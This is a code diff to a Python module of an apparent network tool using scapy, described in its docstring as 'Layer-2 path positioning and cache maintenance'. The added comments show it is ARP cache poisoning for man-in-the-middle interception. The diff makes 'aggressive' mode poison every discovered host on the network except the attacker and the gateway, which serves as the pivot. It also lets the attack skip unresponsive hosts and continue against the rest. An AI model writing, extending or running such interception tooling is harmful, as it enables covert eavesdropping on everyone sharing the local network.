@@ -1,5 +1,6 @@
 """ARP module for Layer-2 path positioning and cache maintenance."""
 
+import logging
 import threading
 import time
 
@@ -7,6 +8,8 @@ from scapy.all import ARP, Ether, conf, get_if_hwaddr, sendp, srp
 
 from nettool.config import OperationMode
 from nettool.modules.base import BaseModule
+
+logger = logging.getLogger("nettool.arp")
 
 
 def _resolve_mac(ip: str, iface: str) -> str:
@@ -44,14 +47,26 @@ class ArpModule(BaseModule):
         )
 
         if self.config.mode is OperationMode.AGGRESSIVE:
-            target_ips = [h.ip for h in self.context.hosts]
+            # Poison every discovered host EXCEPT ourselves and the gateway: the
+            # gateway is the MitM pivot, not a victim, and discovery only filters
+            # out our own IP (so the gateway is still present in context.hosts).
+            excluded = {self.gateway_ip, self.context.local_ip}
+            target_ips = [h.ip for h in self.context.hosts if h.ip not in excluded]
         else:
             target_ips = list(self.config.targets)
         if not target_ips:
             raise RuntimeError("ARP module has no targets (set --targets or use aggressive mode).")
 
-        # {target_ip: target_mac}, resolved once up front.
-        self.targets = {ip: _resolve_mac(ip, self.iface) for ip in target_ips}
+        # Resolve each target's MAC once up front. Skip (don't abort on) hosts
+        # that don't answer, so one unreachable host can't kill the whole run.
+        self.targets: dict[str, str] = {}
+        for ip in target_ips:
+            try:
+                self.targets[ip] = _resolve_mac(ip, self.iface)
+            except RuntimeError as exc:
+                logger.warning("Skipping unreachable target %s: %s", ip, exc)
+        if not self.targets:
+            raise RuntimeError("ARP module: no targets responded to ARP resolution.")
 
         self._stop = threading.Event()
         self._thread = threading.Thread(target=self._loop, daemon=True)
